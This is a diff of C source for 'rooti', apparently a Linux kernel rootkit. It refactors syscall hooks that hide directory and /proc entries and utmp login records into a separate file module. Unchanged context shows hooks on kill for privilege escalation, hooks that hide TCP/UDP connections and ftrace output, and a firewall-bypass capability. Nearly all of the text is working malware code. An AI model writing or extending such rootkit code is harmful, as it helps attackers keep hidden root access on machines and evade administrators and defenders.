@@ -12,11 +12,10 @@
 #include <linux/ftrace.h>
 #include <net/sock.h>
 #include <net/tcp.h>
+#include "modules/file.h"
 #include "capabilities/privilege.h"
 #include "capabilities/unloading.h"
 #include "capabilities/fw_bypass.h"
-#include "capabilities/hiding/dentry.h"
-#include "capabilities/hiding/login.h"
 #include "hook.h"
 #include "module.h"
 #include "state.h"
@@ -47,14 +46,10 @@ enum rooti_signal {
     ROOTI_SIG_PROC_PE       = 64
 };
 
-struct inode *utmp_inode;
-struct inode *proc_inode;
-
 static LIST_HEAD(rooti_sticky_pids);
+static LIST_HEAD(rooti_hidden_pids);
 
 static asmlinkage long (*orig_kill)(const struct pt_regs *regs);
-static asmlinkage long (*orig_pread64)(const struct pt_regs *regs);
-static asmlinkage long (*orig_getdents64)(const struct pt_regs *regs);
 
 static int (*orig_tcp4_seq_show)(struct seq_file *seq, void *v);
 static int (*orig_udp4_seq_show)(struct seq_file *seq, void *v);
@@ -99,52 +94,6 @@ static asmlinkage long hook_kill(const struct pt_regs *regs)
     default:
         return orig_kill(regs);
     }
-}
-
-static asmlinkage long hook_pread64(const struct pt_regs *regs) {
-    int fd = regs->di;
-    char *user_buf = (char *)regs->si;
-    size_t count = regs->dx;
-    struct file *file;
-
-    size_t nread = orig_pread64(regs);
-    if (nread < 0)
-        return nread;
-
-    file = fget(fd);
-    if (file == NULL) {
-        ROOTI_DEBUG("fget() failed");
-        return nread;
-    }
-
-    if (file->f_inode == utmp_inode)
-        rooti_hide_login_entry(user_buf, count);
-
-    fput(file);
-    return nread;
-}
-
-static asmlinkage long hook_getdents64(const struct pt_regs *regs)
-{
-    int fd = regs->di;
-    struct linux_dirent64 *user_buf = (struct linux_dirent64 *)regs->si;
-    struct file *file;
-    int ret;
-
-    int nread = orig_getdents64(regs);
-    if (nread < 0)
-        return nread;
-
-    file = fget(fd);
-    if (file == NULL) {
-        ROOTI_DEBUG("fget() failed");
-        return nread;
-    }
-
-    ret = rooti_hide_dir_entries(user_buf, nread, file->f_inode == proc_inode);
-
-    fput(file);
-    return ret;
 }
 
 static int hook_tcp4_seq_show(struct seq_file *seq, void *v)
@@ -437,8 +386,6 @@ static int hook_ftrace_seq_show(struct seq_file *m, void *v)
 
 struct rooti_hook rooti_hooks[] = {
     ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_kill"), hook_kill, &orig_kill),
-    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_pread64"), hook_pread64, &orig_pread64),
-    ROOTI_HOOK(ROOTI_SYSCALL_NAME("sys_getdents64"), hook_getdents64, &orig_getdents64),
     ROOTI_HOOK("tcp4_seq_show", hook_tcp4_seq_show, &orig_tcp4_seq_show),
     ROOTI_HOOK("udp4_seq_show", hook_udp4_seq_show, &orig_udp4_seq_show),
 #ifndef ROOTI_CONFIG_PCAP_FILTER_METHOD_BPF
@@ -453,26 +400,13 @@ struct rooti_hook rooti_hooks[] = {
     ROOTI_HOOK("urandom_read_iter", hook_random_read_iter, &orig_urandom_read_iter)
 };
 
-struct rooti_module rooti_modules[] = {};
+struct rooti_module rooti_modules[] = {
+    ROOTI_MODULE("file", rooti_file_module_load, rooti_file_module_unload)
+};
 
 static int __init rooti_init(void)
 {
     int err;
-    struct path path;
-
-    err = kern_path("/var/run/utmp", LOOKUP_FOLLOW, &path);
-    if (err) {
-        ROOTI_DEBUG("kern_path() failed: %d", err);
-        return err;
-    }
-    utmp_inode = path.dentry->d_inode;
-
-    err = kern_path("/proc", LOOKUP_FOLLOW, &path);
-    if (err) {
-        ROOTI_DEBUG("kern_path() failed: %d", err);
-        return err;
-    }
-    proc_inode = path.dentry->d_inode;
 
     err = rooti_syms_resolve();
     if (err) {
